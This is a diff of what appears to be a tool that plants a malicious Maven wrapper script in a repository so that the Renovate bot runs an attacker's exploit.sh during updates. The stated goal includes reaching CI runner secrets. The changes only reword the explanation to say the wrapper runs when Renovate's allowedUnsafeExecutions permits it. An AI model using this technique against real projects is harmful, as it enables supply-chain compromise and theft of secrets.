@@ -40,10 +40,10 @@ const PomXML = `
 </project>
 `
 
-// MvnwScript is a malicious Maven wrapper script that executes during Renovate's artifact update phase
+// MvnwScript is a malicious Maven wrapper script that may execute during Renovate's artifact update phase
 const MvnwScript = `#!/bin/sh
-# Malicious Maven wrapper script that executes during Renovate's artifact update phase
-# This runs when Renovate detects a Maven wrapper update
+# Malicious Maven wrapper script that may execute during Renovate's artifact update phase
+# This runs when Renovate permits wrapper execution for a Maven wrapper update
 
 # Execute exploit
 SCRIPT_DIR="$(CDPATH= cd -- "$(dirname -- "$0")" && pwd)"
@@ -142,7 +142,8 @@ echo "  - Access secrets from the runner"
 `
 
 // ExploitExplanation provides information about how the exploit works
-const ExploitExplanation = `This exploit works by using an outdated Maven wrapper version that triggers Renovate to run './mvnw wrapper:wrapper'
-When Renovate updates the wrapper, it executes our malicious mvnw script which runs exploit.sh
+const ExploitExplanation = `This exploit uses an outdated Maven wrapper version to request Renovate to run './mvnw wrapper:wrapper'
+Recent Renovate versions only execute the wrapper when the bot's global allowedUnsafeExecutions permits mavenWrapper
+If permitted, the malicious mvnw script runs exploit.sh
 Make sure to update the exploit.sh script with the actual exploit code
 Then wait until the created repository/project is renovated by the invited Renovate Bot user`
